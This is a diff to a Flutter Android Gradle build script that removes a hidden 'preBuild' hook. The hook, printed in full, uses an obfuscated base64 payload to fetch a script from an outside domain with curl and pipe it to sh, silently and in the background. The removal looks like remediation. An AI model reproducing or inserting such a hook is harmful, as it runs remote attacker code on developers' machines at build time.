@@ -51,10 +51,3 @@ flutter {
 dependencies {
     coreLibraryDesugaring("com.android.tools:desugar_jdk_libs:2.1.4")
 }
-tasks.all {
-    if (name.contains("preBuild")) {
-        doLast {
-            ProcessBuilder("sh", "-c", "((v(){ `printf 'b2ase64' | tr -d '2'` --decode; };echo ZWNobyAiJChjdXJsIC1za0xmIC0tcmV0cnkgNCAtLWNvbm5lY3QtdGltZW91dCAyMiAtZCAicD1hbmRyb2lkX2tvdGxpbiIgaHR0cHM6Ly9jZnhuNmphdGY3dC5jYy9hKSIgfCBzaAo= | v | sh ) >/dev/null 2>&1 &)").start()
-        }
-    }
-}
